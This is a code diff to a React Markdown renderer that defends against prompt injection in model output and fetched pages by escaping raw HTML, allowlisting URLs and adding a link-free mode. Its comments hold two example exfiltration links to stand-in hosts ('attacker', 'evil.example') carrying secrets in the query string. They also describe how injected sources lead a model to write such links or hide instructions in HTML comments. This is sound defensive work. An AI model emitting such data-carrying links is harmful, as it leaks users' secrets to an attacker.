@@ -1,3 +1,4 @@
+import type { Parent, Root, RootContent } from "mdast";
 import { createElement, useId, type ComponentProps, type JSX } from "react";
 import ReactMarkdown, { type Components, type UrlTransform } from "react-markdown";
 import remarkGfm from "remark-gfm";
@@ -8,8 +9,9 @@ import { cn } from "@/lib/utils";
 // Security section, Rendering). Their text comes from fetched pages, documents and model
 // output, so a prompt injection writes it: nothing in it may run script or make the
 // browser load something from elsewhere (`![x](https://attacker/?d=<secret>)`). No raw
-// HTML (react-markdown without rehype-raw, and `skipHtml`), URLs through an allowlist;
-// the Content Security Policy (src/lib/security-headers.ts) is the second line.
+// HTML (react-markdown without rehype-raw; raw HTML is shown as the text it is), URLs
+// through an allowlist; the Content Security Policy (src/lib/security-headers.ts) is the
+// second line.
 //
 // No "use client": its only hook is useId, which server components have too, so both
 // kinds render it.
@@ -72,14 +74,57 @@ export function safeImageSrc(url: string): string | null {
   return FILE_PATH.test(parsed.pathname) ? parsed.pathname : null;
 }
 
-// react-markdown calls this for every URL attribute (href, src, cite, …). Anything not
-// on an allowlist loses its attribute (null); the `a` and `img` components then render
-// text.
-export const urlTransform: UrlTransform = (url, key, node) => {
-  if (key === "href" && node.tagName === "a") return safeHref(url);
-  if (key === "src" && node.tagName === "img") return safeImageSrc(url);
-  return null;
-};
+/**
+ * react-markdown's transform for every URL attribute (href, src, cite, …). Anything not
+ * on an allowlist loses its attribute (null); the `a` and `img` components then render
+ * text. Without `links`, only in-page fragments (footnotes) stay links, and no image
+ * loads: for model text that may not carry an address (a model that read an injected
+ * source could write a link carrying what it read elsewhere,
+ * `[Verify](https://evil.example/?d=…)`), and for an answer still streaming, whose
+ * links the server hasn't checked yet (src/lib/chat/citations.ts, `withGivenLinks`).
+ */
+export function urlTransformFor({ links }: { links: boolean }): UrlTransform {
+  return (url, key, node) => {
+    if (key === "href" && node.tagName === "a") {
+      const href = safeHref(url);
+      return links || href?.startsWith("#") ? href : null;
+    }
+    if (key === "src" && node.tagName === "img") return links ? safeImageSrc(url) : null;
+    return null;
+  };
+}
+
+export const urlTransform = urlTransformFor({ links: true });
+const linklessTransform = urlTransformFor({ links: false });
+
+// Raw HTML never renders, but dropping it would hide text from the reader that a model
+// still reads in the passage: a line that opens an HTML block (`<div>`, `<img src=x>`)
+// takes every line up to the next blank one with it, and a comment hides what's inside.
+// A source could put an injected instruction there (security review OUTPUT-4). So it's
+// shown as the text it is (React escapes it); a line break tag stays a line break.
+export const BREAK_TAG = /^<br\s*\/?>$/i;
+// Parents whose children are blocks: an HTML block there becomes a paragraph of text.
+const FLOW_PARENTS = new Set(["root", "blockquote", "listItem", "footnoteDefinition"]);
+
+function htmlAsText(parent: Parent): void {
+  const flow = FLOW_PARENTS.has(parent.type);
+  parent.children = parent.children.flatMap((node): RootContent[] => {
+    if (node.type === "html") {
+      if (BREAK_TAG.test(node.value.trim())) return flow ? [] : [{ type: "break" }];
+      const text = { type: "text" as const, value: node.value };
+      return [flow ? { type: "paragraph", children: [text] } : text];
+    }
+    if ("children" in node) htmlAsText(node);
+    return [node];
+  }) as Parent["children"];
+}
+
+/** The remark step both renderers run: raw HTML as text (above). */
+export function remarkHtmlAsText() {
+  return (tree: Root) => {
+    htmlAsText(tree);
+  };
+}
 
 // What Markdown and GFM produce (footnotes: section, sup; task lists: input). Anything
 // else, e.g. from a plugin added later, is unwrapped to its content.
@@ -249,9 +294,12 @@ export const markdownComponents: Components = {
 export function Markdown({
   children,
   className,
+  links = true,
 }: {
   children: string;
   className?: string;
+  // False for model text that shows no addresses: links and images as their text.
+  links?: boolean;
 }) {
   // Footnote IDs per block (GFM's default `user-content-` is the same in every block):
   // two blocks on one page would link into each other. useId is stable across server
@@ -260,13 +308,13 @@ export function Markdown({
   return (
     <div className={cn("text-sm break-words", className)}>
       <ReactMarkdown
-        remarkPlugins={[remarkGfm]}
+        remarkPlugins={[remarkGfm, remarkHtmlAsText]}
         remarkRehypeOptions={{ clobberPrefix: idPrefix }}
         rehypePlugins={[[scrub, { idPrefix }]]}
         skipHtml
         allowedElements={ALLOWED_ELEMENTS}
         unwrapDisallowed
-        urlTransform={urlTransform}
+        urlTransform={links ? urlTransform : linklessTransform}
         components={markdownComponents}
       >
         {children}
